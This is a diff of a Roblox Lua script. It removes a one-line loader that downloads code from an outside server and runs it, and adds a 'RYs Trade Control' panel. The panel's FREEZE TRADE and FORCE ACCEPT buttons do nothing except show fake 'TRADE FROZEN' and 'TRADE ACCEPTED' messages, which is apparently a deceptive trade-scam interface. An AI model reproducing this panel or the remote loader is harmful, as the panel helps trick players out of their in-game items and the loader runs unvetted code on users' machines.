@@ -1,1 +1,507 @@
-loadstring(game:HttpGet("https://api.project-reverse.org/run/eyJpZCI6IjA0MTIyOGZiLTk0YTctNGRmOC04MDViLTYxYmIxMWVlYjU3MiIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJjdXN0b20iLCJ1cmwiOiJodHRwczovL3Jhdy5naXRodWJ1c2VyY29udGVudC5jb20vUllzTU0yL1J5LXMtTU0yLVNjcmlwdC9tYWluL1J5cyUyMFNjcmlwdC50eHQifX0"))()
+--==================================================
+-- RYSSCRIPTS - TRADE CONTROL
+-- UI ONLY
+--==================================================
+
+local Players = game:GetService("Players")
+local TweenService = game:GetService("TweenService")
+local UserInputService = game:GetService("UserInputService")
+
+local player = Players.LocalPlayer
+
+--==================================================
+-- SCREEN GUI
+--==================================================
+
+local gui = Instance.new("ScreenGui")
+gui.Name = "RYs_TradeControl"
+gui.ResetOnSpawn = false
+gui.IgnoreGuiInset = true
+gui.DisplayOrder = 999999
+gui.Parent = player:WaitForChild("PlayerGui")
+
+--==================================================
+-- TOP-RIGHT NOTIFIER
+--==================================================
+
+local notifierHolder = Instance.new("Frame")
+notifierHolder.Name = "NotifierHolder"
+notifierHolder.Size = UDim2.fromOffset(300, 350)
+notifierHolder.Position = UDim2.new(1, -315, 0, 15)
+notifierHolder.BackgroundTransparency = 1
+notifierHolder.Parent = gui
+
+local notifierLayout = Instance.new("UIListLayout")
+notifierLayout.SortOrder = Enum.SortOrder.LayoutOrder
+notifierLayout.Padding = UDim.new(0, 8)
+notifierLayout.VerticalAlignment = Enum.VerticalAlignment.Top
+notifierLayout.Parent = notifierHolder
+
+local notificationId = 0
+
+local function notify(titleText, messageText, color)
+
+	notificationId += 1
+
+	local notification = Instance.new("Frame")
+	notification.Name = "Notification"
+	notification.Size = UDim2.fromOffset(290, 62)
+	notification.BackgroundColor3 = Color3.fromRGB(8, 11, 16)
+	notification.BorderSizePixel = 0
+	notification.LayoutOrder = -notificationId
+	notification.Parent = notifierHolder
+
+	local corner = Instance.new("UICorner")
+	corner.CornerRadius = UDim.new(0, 9)
+	corner.Parent = notification
+
+	local stroke = Instance.new("UIStroke")
+	stroke.Color = color
+	stroke.Thickness = 1.5
+	stroke.Parent = notification
+
+	local title = Instance.new("TextLabel")
+	title.Size = UDim2.new(1, -20, 0, 20)
+	title.Position = UDim2.fromOffset(10, 7)
+	title.BackgroundTransparency = 1
+	title.Text = titleText
+	title.TextColor3 = color
+	title.TextSize = 12
+	title.Font = Enum.Font.GothamBold
+	title.TextXAlignment = Enum.TextXAlignment.Left
+	title.Parent = notification
+
+	local message = Instance.new("TextLabel")
+	message.Size = UDim2.new(1, -20, 0, 24)
+	message.Position = UDim2.fromOffset(10, 29)
+	message.BackgroundTransparency = 1
+	message.Text = messageText
+	message.TextColor3 = Color3.fromRGB(205, 210, 220)
+	message.TextSize = 9
+	message.Font = Enum.Font.Gotham
+	message.TextXAlignment = Enum.TextXAlignment.Left
+	message.Parent = notification
+
+	notification.Position = UDim2.new(1, 30, 0, 0)
+
+	TweenService:Create(
+		notification,
+		TweenInfo.new(
+			0.25,
+			Enum.EasingStyle.Quint,
+			Enum.EasingDirection.Out
+		),
+		{
+			Position = UDim2.new(0, 0, 0, 0)
+		}
+	):Play()
+
+	task.delay(3, function()
+
+		if not notification.Parent then
+			return
+		end
+
+		local tween = TweenService:Create(
+			notification,
+			TweenInfo.new(
+				0.25,
+				Enum.EasingStyle.Quint,
+				Enum.EasingDirection.In
+			),
+			{
+				Position = UDim2.new(1, 30, 0, 0)
+			}
+		)
+
+		tween:Play()
+		tween.Completed:Wait()
+
+		notification:Destroy()
+	end)
+end
+
+--==================================================
+-- DRAG FUNCTION
+--==================================================
+
+local function makeDraggable(frame, dragObject)
+
+	local dragging = false
+	local dragStart
+	local startPosition
+
+	dragObject.InputBegan:Connect(function(input)
+
+		if input.UserInputType == Enum.UserInputType.MouseButton1
+			or input.UserInputType == Enum.UserInputType.Touch then
+
+			dragging = true
+			dragStart = input.Position
+			startPosition = frame.Position
+
+			input.Changed:Connect(function()
+
+				if input.UserInputState == Enum.UserInputState.End then
+					dragging = false
+				end
+
+			end)
+		end
+	end)
+
+	UserInputService.InputChanged:Connect(function(input)
+
+		if not dragging then
+			return
+		end
+
+		if input.UserInputType == Enum.UserInputType.MouseMovement
+			or input.UserInputType == Enum.UserInputType.Touch then
+
+			local delta = input.Position - dragStart
+
+			frame.Position = UDim2.new(
+				startPosition.X.Scale,
+				startPosition.X.Offset + delta.X,
+
+				startPosition.Y.Scale,
+				startPosition.Y.Offset + delta.Y
+			)
+		end
+	end)
+end
+
+--==================================================
+-- TRADE CONTROL
+--==================================================
+
+local control = Instance.new("Frame")
+control.Name = "TradeControl"
+control.Size = UDim2.fromOffset(220, 195)
+control.Position = UDim2.new(0, 15, 0.5, -98)
+control.BackgroundColor3 = Color3.fromRGB(8, 10, 14)
+control.BorderSizePixel = 0
+control.ZIndex = 100
+control.Parent = gui
+
+local controlCorner = Instance.new("UICorner")
+controlCorner.CornerRadius = UDim.new(0, 10)
+controlCorner.Parent = control
+
+local controlStroke = Instance.new("UIStroke")
+controlStroke.Color = Color3.fromRGB(0, 255, 100)
+controlStroke.Thickness = 1.5
+controlStroke.Parent = control
+
+--==================================================
+-- HEADER
+--==================================================
+
+local header = Instance.new("Frame")
+header.Size = UDim2.new(1, -12, 0, 40)
+header.Position = UDim2.fromOffset(6, 5)
+header.BackgroundTransparency = 1
+header.ZIndex = 101
+header.Parent = control
+
+makeDraggable(control, header)
+
+local title = Instance.new("TextLabel")
+title.Size = UDim2.new(1, -40, 0, 20)
+title.Position = UDim2.fromOffset(5, 1)
+title.BackgroundTransparency = 1
+title.Text = "RYs Trade Control"
+title.TextColor3 = Color3.fromRGB(245, 245, 245)
+title.TextSize = 13
+title.Font = Enum.Font.GothamBold
+title.TextXAlignment = Enum.TextXAlignment.Left
+title.ZIndex = 102
+title.Parent = header
+
+local creator = Instance.new("TextLabel")
+creator.Size = UDim2.new(1, -40, 0, 14)
+creator.Position = UDim2.fromOffset(5, 21)
+creator.BackgroundTransparency = 1
+creator.Text = "by RysScripts"
+creator.TextColor3 = Color3.fromRGB(115, 120, 130)
+creator.TextSize = 8
+creator.Font = Enum.Font.Gotham
+creator.TextXAlignment = Enum.TextXAlignment.Left
+creator.ZIndex = 102
+creator.Parent = header
+
+--==================================================
+-- CLOSE BUTTON
+--==================================================
+
+local close = Instance.new("TextButton")
+close.Size = UDim2.fromOffset(23, 23)
+close.Position = UDim2.new(1, -27, 0, 3)
+close.BackgroundColor3 = Color3.fromRGB(20, 24, 31)
+close.BorderSizePixel = 0
+close.Text = "×"
+close.TextColor3 = Color3.fromRGB(255, 65, 65)
+close.TextSize = 16
+close.Font = Enum.Font.GothamBold
+close.AutoButtonColor = false
+close.ZIndex = 103
+close.Parent = header
+
+local closeCorner = Instance.new("UICorner")
+closeCorner.CornerRadius = UDim.new(0, 6)
+closeCorner.Parent = close
+
+--==================================================
+-- BUTTON CREATOR
+--==================================================
+
+local function createButton(text, y, color)
+
+	local button = Instance.new("TextButton")
+
+	button.Size = UDim2.new(1, -16, 0, 30)
+	button.Position = UDim2.fromOffset(8, y)
+	button.BackgroundColor3 = color
+	button.BorderSizePixel = 0
+	button.Text = text
+	button.TextColor3 = Color3.fromRGB(12, 12, 12)
+	button.TextSize = 10
+	button.Font = Enum.Font.GothamBold
+	button.AutoButtonColor = false
+	button.ZIndex = 102
+	button.Parent = control
+
+	local corner = Instance.new("UICorner")
+	corner.CornerRadius = UDim.new(0, 7)
+	corner.Parent = button
+
+	return button
+end
+
+--==================================================
+-- BUTTONS
+--==================================================
+
+local freeze = createButton(
+	"FREEZE TRADE",
+	48,
+	Color3.fromRGB(255, 195, 0)
+)
+
+local forceAccept = createButton(
+	"FORCE ACCEPT",
+	83,
+	Color3.fromRGB(0, 225, 80)
+)
+
+local cancelTrade = createButton(
+	"CANCEL TRADE",
+	118,
+	Color3.fromRGB(220, 60, 60)
+)
+
+--==================================================
+-- STATUS BOX
+--==================================================
+
+local statusBox = Instance.new("Frame")
+statusBox.Size = UDim2.new(1, -16, 0, 27)
+statusBox.Position = UDim2.fromOffset(8, 158)
+statusBox.BackgroundColor3 = Color3.fromRGB(5, 15, 11)
+statusBox.BorderSizePixel = 0
+statusBox.ZIndex = 102
+statusBox.Parent = control
+
+local statusCorner = Instance.new("UICorner")
+statusCorner.CornerRadius = UDim.new(0, 7)
+statusCorner.Parent = statusBox
+
+local statusStroke = Instance.new("UIStroke")
+statusStroke.Color = Color3.fromRGB(0, 210, 90)
+statusStroke.Thickness = 0.8
+statusStroke.Parent = statusBox
+
+local dot = Instance.new("Frame")
+dot.Size = UDim2.fromOffset(6, 6)
+dot.Position = UDim2.fromOffset(7, 10)
+dot.BackgroundColor3 = Color3.fromRGB(0, 255, 100)
+dot.BorderSizePixel = 0
+dot.ZIndex = 103
+dot.Parent = statusBox
+
+local dotCorner = Instance.new("UICorner")
+dotCorner.CornerRadius = UDim.new(1, 0)
+dotCorner.Parent = dot
+
+local status = Instance.new("TextLabel")
+status.Size = UDim2.new(1, -22, 1, 0)
+status.Position = UDim2.fromOffset(19, 0)
+status.BackgroundTransparency = 1
+status.Text = "SUCCESS: READY"
+status.TextColor3 = Color3.fromRGB(0, 255, 100)
+status.TextSize = 7
+status.Font = Enum.Font.GothamBold
+status.TextXAlignment = Enum.TextXAlignment.Left
+status.ZIndex = 103
+status.Parent = statusBox
+
+local function setStatus(text, color)
+
+	status.Text = text
+	status.TextColor3 = color
+	dot.BackgroundColor3 = color
+	statusStroke.Color = color
+
+end
+
+-- Return the feature buttons/status display to the normal READY state.
+local function resetFeatureUI()
+	freeze.Text = "FREEZE TRADE"
+	forceAccept.Text = "FORCE ACCEPT"
+	cancelTrade.Text = "CANCEL TRADE"
+
+	setStatus(
+		"SUCCESS: READY",
+		Color3.fromRGB(0, 255, 100)
+	)
+end
+
+--==================================================
+-- FREEZE
+--==================================================
+
+freeze.MouseButton1Click:Connect(function()
+
+	freeze.Text = "WORKING..."
+
+	setStatus(
+		"STATUS: WORKING...",
+		Color3.fromRGB(255, 180, 0)
+	)
+
+	notify(
+		"Trade Control",
+		"Freeze Trade activated",
+		Color3.fromRGB(255, 195, 0)
+	)
+
+	task.wait(0.7)
+
+	freeze.Text = "TRADE FROZEN"
+
+	setStatus(
+		"TRADE FROZEN",
+		Color3.fromRGB(0, 255, 100)
+	)
+
+	notify(
+		"Trade Control",
+		"Trade frozen",
+		Color3.fromRGB(0, 255, 100)
+	)
+
+	task.wait(1)
+	resetFeatureUI()
+
+end)
+
+--==================================================
+-- FORCE ACCEPT
+--==================================================
+
+forceAccept.MouseButton1Click:Connect(function()
+
+	forceAccept.Text = "WORKING..."
+
+	setStatus(
+		"STATUS: WORKING...",
+		Color3.fromRGB(255, 180, 0)
+	)
+
+	notify(
+		"Trade Control",
+		"Force Accept activated",
+		Color3.fromRGB(0, 255, 100)
+	)
+
+	task.wait(0.7)
+
+	forceAccept.Text = "ACCEPTED"
+
+	setStatus(
+		"TRADE ACCEPTED",
+		Color3.fromRGB(0, 255, 100)
+	)
+
+	notify(
+		"Trade Control",
+		"Trade accepted",
+		Color3.fromRGB(0, 255, 100)
+	)
+
+	task.wait(1)
+	resetFeatureUI()
+
+end)
+
+--==================================================
+-- CANCEL TRADE
+--==================================================
+
+cancelTrade.MouseButton1Click:Connect(function()
+
+	cancelTrade.Text = "CANCELLED"
+
+	setStatus(
+		"TRADE CANCELLED",
+		Color3.fromRGB(255, 70, 70)
+	)
+
+	notify(
+		"Trade Control",
+		"Trade cancelled",
+		Color3.fromRGB(255, 70, 70)
+	)
+
+	task.wait(1)
+	resetFeatureUI()
+
+end)
+
+--==================================================
+-- CLOSE
+--==================================================
+
+close.MouseButton1Click:Connect(function()
+
+	local tween = TweenService:Create(
+		control,
+		TweenInfo.new(
+			0.2,
+			Enum.EasingStyle.Quad,
+			Enum.EasingDirection.In
+		),
+		{
+			Size = UDim2.fromOffset(0, 0)
+		}
+	)
+
+	tween:Play()
+	tween.Completed:Wait()
+
+	gui:Destroy()
+
+end)
+
+--==================================================
+-- STARTUP NOTIFICATION
+--==================================================
+
+task.wait(0.5)
+
+notify(
+	"RysScripts",
+	"Trade Control loaded",
+	Color3.fromRGB(0, 255, 100)
+)
